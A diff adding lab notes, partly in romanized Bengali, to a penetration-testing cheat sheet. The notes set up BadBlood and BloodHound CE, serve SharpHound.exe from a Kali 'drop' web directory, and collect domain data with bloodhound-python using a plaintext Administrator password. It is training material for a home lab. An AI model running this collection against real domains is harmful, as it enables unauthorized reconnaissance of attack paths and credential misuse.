@@ -300,6 +300,137 @@ sekurlsa::logonpasswords
 
 https://github.com/ParrotSec/mimikatz
 
+\
+## ** BloodHound  ** ##
+
+##**server powershell full command  **
+
+1.Lab Network back to (NAT and change ip automatic):
+
+
+New-Item -ItemType Directory -Path "C:\Tools" -Force
+[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+Invoke-WebRequest -Uri "https://github.com/davidprowe/BadBlood/archive/refs/heads/master.zip" -OutFile "C:\Tools\BadBlood.zip"
+Expand-Archive -Path "C:\Tools\BadBlood.zip" -DestinationPath "C:\Tools" -Force
+Rename-Item -Path "C:\Tools\BadBlood-master" -NewName "BadBlood"
+Get-ChildItem C:\Tools\BadBlood
+
+
+1.Lab Network back to (Host-Only check ip):
+
+2. VM Snapshot
+   
+# Disclaimer Screen Bypass:
+
+•	PowerShell windows –bethore click- keyboard-e Enter
+ Screen-e confirmation prompt -badblood
+
+
+ 
+##  ** Kali Linux ** ##
+
+Kali VMware top menu VM -> Settings -> Network Adapter- NAT select
+
+## Kali terminal 
+
+sudo apt update
+
+sudo apt install -y docker.io docker-compose-plugin
+
+sudo systemctl enable --now docker
+
+# # ** IF error then run ** ##
+
+sudo apt update
+
+sudo apt install -y docker.io docker-compose
+
+sudo systemctl enable --now docker
+
+
+## ** then **
+
+select -No if a dashboard 
+
+## ** Docker Service Start & BloodHound CE Download **
+
+sudo systemctl enable --now docker
+sudo mkdir -p /bloodhound
+cd /bloodhound
+sudo curl -L https://ghst.ly/getbhce -o docker-compose.yml
+sudo docker-compose up -d
+
+
+#Verify: sudo docker compose ps - Enter—6/6 containers Up / healthy
+
+## ** Initial Admin Password **
+
+sudo docker-compose logs bloodhound | grep -i "Initial Password Set To:"
+
+
+##  Kali Browser (Firefox):
+
+http://localhost:8080/ui/login
+
+then Username: admin and Password: oporer copy kora Initial Password
+
+Login credentials dao:
+
+•	Username: admin
+
+•	Password: ri3Zywdn0vgMNgKumxB7IcDgf8ePlRZz(found from initial admin password )
+
+•	First login if ask for new password—set a new password and submit .
+
+•	1Download and Extract SharpHound:.
+
+•	Browser- download a collector link-e click -> go SharpHound section-latest ZIP file- download and extract koro (
+
+VM -> Settings -> Network Adapter- Kali VM-- Host-Only
+
+
+Sudo su
+
+sudo mkdir -p /var/www/html/drop && sudo find ~/Downloads -name "SharpHound.exe" -exec cp {} /var/www/html/drop/ \; && sudo systemctl start apache2
+
+##  ** if error then use **
+
+cd /home/kali/Downloads
+unzip -o *SharpHound*.zip
+sudo find /home/kali/Downloads -name "SharpHound.exe" -exec cp {} /var/www/html/drop/ \;
+sudo systemctl start apache2
+ls -l /var/www/html/drop/
+
+
+#  ** Windows 10 browser **
+
+http://192.168.10.3/drop/
+
+•	SharpHound.exe-t click kore download
+
+
+##  ** Kali  **  ##
+
+## ** new terminal cd download  **
+
+mkdir -p ~/bh_data && cd ~/bh_data
+bloodhound-python -u Administrator -p 'poi*8' -d lopa.com -ns 192.168.10.1 -c All –zip
+
+##Note: Jodi bloodhound-python: command not found dekhay, tahole samoyik bhabe Kali-te NAT adapter diye sudo apt update && sudo apt install -y bloodhound.py kore abar Host-Only lab network-e firie ene oporer command-ta chalabe).
+
+
+## 1. BloodHound CE UI-te ZIP File-ta Upload Koro
+
+## copy the zip in Desktop 
+
+cp ~/bh_data/20261212024012_bloodhound.zip /home/kali/Desktop/ && chmod 644 /home/kali/Desktop/20261212024012_bloodhound.zip
+
+•	Kali-r Firefox browser-e http://localhost:8080 -Upload Data 
+
+•	Verify: Top-right ba Administration -> File Ingest tab-e upload status Complete 
+
+
+
 
 
 
